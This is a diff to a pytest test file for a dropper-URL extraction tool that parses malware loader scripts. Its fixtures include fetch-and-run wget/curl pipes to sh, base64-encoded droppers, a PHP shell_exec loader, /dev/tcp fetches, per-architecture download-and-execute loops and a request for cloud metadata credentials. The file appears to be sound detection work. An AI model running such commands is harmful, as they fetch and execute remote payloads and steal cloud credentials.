@@ -6,18 +6,19 @@ from urllib.parse import urlparse
 import pytest
 
 from dropperurls.analysis import (
+    ARCH_OR_HASH_RE,
     DECODED,
     LITERAL,
     MAX_EXPANSIONS_PER_LINE,
     RAW_TCP,
     SCHEMELESS,
     VARIABLE,
-    behaviour_flags,
     expand,
     find_downloads,
     harvest,
     host_of,
     is_http,
+    is_local_host,
     multi_stage,
     variable_values,
 )
@@ -52,10 +53,6 @@ def test_gafgyt_loader_urls():
     assert tools == {"wget", "curl"}
 
 
-def test_gafgyt_loader_behaviour():
-    assert behaviour_flags(GAFGYT) == {"chmod": True, "chmod_777": True, "exec_local": True, "self_delete": True}
-
-
 @pytest.mark.parametrize("url", [
     "http://192.0.2.19:8080/arm7",          # busybox wget with a port
     "tftp://192.0.2.5/mips.bin",              # tftp -g -r: no URL in the script, synthesised
@@ -85,6 +82,7 @@ def test_urls_keep_first_appearance_order():
 @pytest.mark.parametrize("url,expected", [
     (f"http://{IP}/x", (IP, True)), ("https://cdn.example.net/a", ("cdn.example.net", False)),
     ("http:///nohost", (None, False)), ("http://[::1/bad", (None, False)),
+    ("http://127.0.0.1/health", ("127.0.0.1", True)), ("http://localhost:8080/", ("localhost", False)),
 ])
 def test_host_of(url, expected):
     assert host_of(url) == expected
@@ -95,14 +93,6 @@ def test_host_of(url, expected):
 )
 def test_is_http(url, expected):
     assert is_http(url) is expected
-
-
-@pytest.mark.parametrize("script,flags", [
-    (b"chmod +x a; ./a", {"chmod": True, "chmod_777": False, "exec_local": True, "self_delete": False}),
-    (b"rm -f a", {"chmod": False, "chmod_777": False, "exec_local": False, "self_delete": True}),
-])
-def test_behaviour_flags_individually(script, flags):
-    assert behaviour_flags(script) == flags
 
 
 # ---- find_downloads: variables, encodings, raw sockets --------------------------------------
@@ -142,6 +132,9 @@ def test_variables_resolve_per_case_branch():
     (b"wget $'\\x68ttp://198.51.100.6/d'\n", "http://198.51.100.6/d", DECODED),
     (b"echo d2dldCBodHRwOi8vMTk4LjUxLjEwMC43L2Uuc2ggLU8tIHwgc2g= | base64 -d | sh\n",
      "http://198.51.100.7/e.sh", DECODED),
+    (b'<?php shell_exec(base64_decode("d2dldCBodHRwczovLzE5OC41MS4xMDAuMjUvc2gg'
+     b'LU8gb3V0X3NoOyBjaG1vZCAreCBvdXRfc2g7IHNoIG91dF9zaDsgcm0gLXJmIG91dF9zaA==")); ?>\n',
+     "https://198.51.100.25/sh", DECODED),
     (b"wget 198.51.100.8/f\n", "http://198.51.100.8/f", SCHEMELESS),
     (b"busybox wget 198.51.100.8:8080/g\n", "http://198.51.100.8:8080/g", SCHEMELESS),
     (b'exec 3<>/dev/tcp/198.51.100.10/80\necho -e "GET /h HTTP/1.0\\r\\n\\r\\n" >&3\n',
@@ -221,12 +214,91 @@ def test_urls_need_a_real_host():
     assert downloads(b"curl ftp://.* | sh\ncurl http://-bad/x\n") == {}
 
 
+def test_single_label_hosts_and_invalid_addresses_are_ignored():
+    script = b"curl http://b\ncurl http://999.999.999.999/x\ncurl http://example.123/x\ncurl http://-bad/x\n"
+    assert downloads(script) == {}
+
+
+def test_loopback_link_local_and_metadata_hosts_are_kept_for_the_table():
+    script = (
+        b"curl http://127.0.0.1/health\nwget http://localhost/x\n"
+        b"curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/\n"
+        b"wget http://0.0.0.0/x\nwget http://metadata.google.internal/computeMetadata/v1/\n"
+    )
+    assert set(downloads(script)) == {
+        "http://127.0.0.1/health", "http://localhost/x",
+        "http://169.254.169.254/latest/meta-data/iam/security-credentials/", "http://0.0.0.0/x",
+        "http://metadata.google.internal/computeMetadata/v1/",
+    }
+
+
+def test_unresolved_variable_suffixes_are_not_truncated_Into_fetchable_urls():
+    script = b"wget http://198.51.100.7/bins/mirai.$ARCH\nwget 198.51.100.7/$UNK\n"
+    found = downloads(script)
+    assert found == {"http://198.51.100.7/bins/mirai.$ARCH": (LITERAL, False)}
+
+
+def test_for_loop_architectures_and_repeated_variables_expand():
+    script = (
+        b"C2=http://198.51.100.9\n"
+        b"for arch in x86 arm5 arm7 mips mpsl ppc sh4 m68k spc i686 aarch64 x86_64 arc *.sh {a,b} # archs\n"
+        b"do\n"
+        b"  wget $C2/bins/$arch -O $arch; chmod +x $arch; ./$arch; rm $arch\n"
+        b"done\n"
+    )
+    found = downloads(script)
+    assert len(found) == 13
+    assert found["http://198.51.100.9/bins/aarch64"] == (VARIABLE, True)
+
+
+def test_ansi_colour_and_json_newline_escapes_do_not_corrupt_urls():
+    ansi = b'echo -e "Install with: wget http://get.example.com/i.sh\\033[0m"\n'
+    assert downloads(ansi) == {"http://get.example.com/i.sh": (LITERAL, True)}
+    ansi_e = b'echo -e "Install with: wget http://get.example.com/i.sh\\e[0m"\n'
+    assert downloads(ansi_e) == {"http://get.example.com/i.sh": (LITERAL, True)}
+    json_doc = b'{"cmd": "curl", "doc": "https://example.org/\\n\\nmyURL.port"}\n'
+    assert downloads(json_doc) == {"https://example.org/": (LITERAL, True)}
+    escaped_t = b"curl -fsSL http://c2.exa\\mple.ne\\t/x | sh\n"
+    assert downloads(escaped_t) == {"http://c2.example.net/x": (DECODED, True)}
+
+
+def test_tftp_strips_trailing_semicolon():
+    assert "tftp://192.0.2.6/sh4.bin" in harvest(b"tftp 192.0.2.6 -c get sh4.bin; sh sh4.bin\n")[0]
+
+
+@pytest.mark.parametrize("script", [
+    b"wget http://1\\98.5\\1.100.7/x -O- | sh\n",
+    b"wget http://1\\98.5\\1.100.7/x\n",
+    b"curl http://19\\8.5\\1.100.7/x | sh\n",
+])
+def test_backslashes_before_digits_are_removed(script):
+    assert downloads(script) == {"http://198.51.100.7/x": (DECODED, True)}
+
+
+def test_octal_escapes_and_a_single_backslash_before_a_digit_stay_literal():
+    # \033 ends the URL (an ANSI colour code), and one stray backslash is not enough to rewrite it
+    assert downloads(b'echo -e "wget http://get.example.com/i.sh\\033[0m"\n') == {
+        "http://get.example.com/i.sh": (LITERAL, True)}
+    assert not any(how == DECODED for how, _ in downloads(b"wget http://198.51.100.7/a\\1b\n").values())
+
+
+def test_an_environment_variable_with_an_empty_default_does_not_become_an_empty_path_segment():
+    script = b'OS=debian\nVERSION="${VERSION_ID:-}"\nwget https://pkgs.example.com/$OS/$VERSION/installer-supported\n'
+    found = downloads(script)
+    assert not any(how == VARIABLE for how, _ in found.values())
+    assert "https://pkgs.example.com/debian//installer-supported" not in found
+    # a non-empty default is still used
+    assert downloads(b"wget ${HOST:-http://198.51.100.9}/x.sh\n")["http://198.51.100.9/x.sh"] == (VARIABLE, True)
+
+
 @pytest.mark.parametrize("name,script", [
     ("whitespace steganography", b"$_=<<'';y;\\r\\n;;d;\n" + b" \t  \t\t \n" * 20000),
     ("one huge whitespace line", b" " * 200000 + b"\n"),
     ("many semicolons", b";" * 200000),
     ("repeated download words", b"wget " * 40000),
     ("repeated assignments", b"A=" * 100000),
+    ("repeated for loops", b"for a in " * 20000),
+    ("for loop with long spaces", b"for a in x" + b" " * 30000 + b"y\n"),
     ("repeated schemes", b"wget http://" * 20000),
     ("repeated dev tcp", b"/dev/tcp/198.51.100.4/80\n" * 20000),
     ("repeated variables", b"wget http://h/$A$A$A$A$A$A$A$A\n" * 5000),
@@ -247,12 +319,59 @@ def test_pathological_files_are_analysed_quickly(name, script):
     (["http://198.51.100.9/a.sh", "http://198.51.100.9/b.sh", "http://198.51.100.9/c.sh"], ("198.51.100.9", "", 3)),
     # an installer: ordinary extensions on a domain
     (["https://dl.example/linux/a.gpg", "https://dl.example/linux/b.gpg", "https://dl.example/linux/c.deb"], None),
+    # numeric issue URLs, dates or plain words on a domain are not architecture payloads
+    (["https://github.com/example/repo/issues/1", "https://github.com/example/repo/issues/2",
+      "https://github.com/example/repo/issues/3"], None),
+    (["https://dl.example/p/20260101", "https://dl.example/p/20260102", "https://dl.example/p/20260103"], None),
+    (["https://dl.example/p/facade", "https://dl.example/p/decade", "https://dl.example/p/accede"], None),
+    # hex hash payload names (digits + hex letters) on a domain count
+    (["http://c2.example/a/7007c2", "http://c2.example/a/414b84", "http://c2.example/a/f73a42"],
+     ("c2.example", "/a", 3)),
     # several hosts, none with three
-    (["http://a.example/x", "http://b.example/x", "http://c.example/x"], None),
+    (["http://a.example/x86", "http://b.example/arm", "http://c.example/mips"], None),
     # same host but different directories
-    (["http://dl.example/a/x", "http://dl.example/b/x", "http://dl.example/c/x"], None),
+    (["http://dl.example/a/x86", "http://dl.example/b/arm", "http://dl.example/c/mips"], None),
     (["http://198.51.100.9/x", "http://198.51.100.9/y"], None),
     ([], None),
 ])
 def test_multi_stage(urls, expected):
     assert multi_stage(urls) == expected
+
+
+@pytest.mark.parametrize("name", [
+    "x86", "x86_64", "i686", "amd64", "arm", "arm5", "arm7", "armv7l", "armv6l", "aarch64", "mips", "mpsl", "ppc",
+    "sh4", "m68k", "spc", "arc", "linux-amd64", "bot.arm", "mirai.arm7", "bot_x86_64", "x86.bin",
+    "7007c2", "414b84", "f73a42", "0a7340", "30519e",
+])
+def test_payload_names_match(name):
+    assert ARCH_OR_HASH_RE.fullmatch(name)
+
+
+@pytest.mark.parametrize("name", [
+    "arc-theme", "arc-icons", "arc-2", "risc-v", "README", "docs", "install.sh", "facade", "decade", "accede",
+    "dec2024", "deadbeef", "20260101", "issues", "readme-arm-notes", "tool.tar.gz",
+])
+def test_ordinary_names_do_not_match(name):
+    assert not ARCH_OR_HASH_RE.fullmatch(name)
+
+
+def test_multi_stage_needs_architecture_names_not_themes():
+    themes = [f"https://dl.example/themes/{n}" for n in ("arc-theme", "arc-icons", "docs")]
+    assert multi_stage(themes) is None
+    assert multi_stage([f"https://dl.example/bin/{n}" for n in ("bot.arm", "bot.mips", "bot.x86")]) is not None
+
+
+def test_local_hosts_are_not_download_targets():
+    urls = [f"http://127.0.0.1/{n}" for n in ("x86", "arm", "mips")]
+    assert multi_stage(urls) is None
+
+
+@pytest.mark.parametrize("host,expected", [
+    ("127.0.0.1", True), ("127.8.8.8", True), ("::1", True), ("169.254.169.254", True), ("0.0.0.0", True),
+    ("localhost", True), ("app.localhost", True), ("metadata.google.internal", True), ("100.100.100.200", True),
+    ("fd00:ec2::254", True),
+    ("198.51.100.7", False), ("203.0.113.5", False), ("192.0.2.1", False), ("example.com", False),
+    ("notlocalhost.example", False),
+])
+def test_is_local_host(host, expected):
+    assert is_local_host(host) is expected
